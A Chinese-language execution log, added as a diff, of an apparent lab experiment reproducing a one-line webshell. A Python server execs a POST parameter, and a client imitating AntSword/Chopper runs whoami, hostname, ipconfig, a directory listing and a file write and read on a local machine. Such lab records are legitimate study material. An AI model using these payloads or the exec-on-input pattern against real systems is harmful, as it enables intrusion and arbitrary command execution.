@@ -1,0 +1,64 @@
+一句话木马实机复现 —— 真实执行记录
+========================================
+说明：本机未安装 PHP，以下为 Python 忠实复现 eval 机制时的真实输出。
+服务端：vuln_server.py（读取 POST 的 cmd 参数并 exec 执行，等价 PHP 的 eval）
+客户端：webshell_client.py（模拟蚁剑/菜刀连接）
+
+===== [蚁剑] 连接测试 =====
+> payload: print('[连接成功] WebShell 已上线')
+[连接成功] WebShell 已上线
+
+===== [蚁剑] whoami =====
+> payload: import subprocess; print(subprocess.getoutput('whoami'))
+steven-alien\steve
+
+===== [蚁剑] hostname =====
+> payload: import subprocess; print(subprocess.getoutput('hostname'))
+STEVEN-ALIEN
+
+===== [蚁剑] ipconfig =====
+> payload: import subprocess; o=subprocess.getoutput('ipconfig'); print('\n'.join(o.splitlines()[:14]))
+
+Windows IP Configuration
+
+
+Unknown adapter Meta:
+
+   Connection-specific DNS Suffix  . : 
+   IPv4 Address. . . . . . . . . . . : 28.0.0.1
+   Subnet Mask . . . . . . . . . . . : 255.255.255.252
+   Default Gateway . . . . . . . . . : 28.0.0.2
+
+Ethernet adapter 以太网:
+
+   Media State . . . . . . . . . . . : Media disconnected
+
+===== [蚁剑] 目录列表 dir =====
+> payload: import os; print('\n'.join(os.listdir('.')))
+.pnpm-store
+edgeprofile
+edgeprofile2
+evidence_oui.txt
+evidence_rdap.json
+guet.html
+guet_meta.txt
+make_report.py
+pw
+ref
+shell.php
+shots
+vuln_server.py
+webshell_client.py
+一句话木马实验报告.docx
+
+===== [蚁剑] 写入文件 =====
+> payload: open('hacked_by_webshell.txt','w').write('webshell file-write demo ok\n'); print('[已写入] hacked_by_webshell.txt')
+[已写入] hacked_by_webshell.txt
+
+===== [蚁剑] 读取文件验证 =====
+> payload: print(open('hacked_by_webshell.txt').read())
+webshell file-write demo ok
+
+========================================
+结论：whoami/hostname 返回真实用户与主机名 -> 已获得系统命令执行权限；
+ipconfig 读取网络配置；dir 遍历目录；成功读写文件 -> 具备任意文件读写能力。
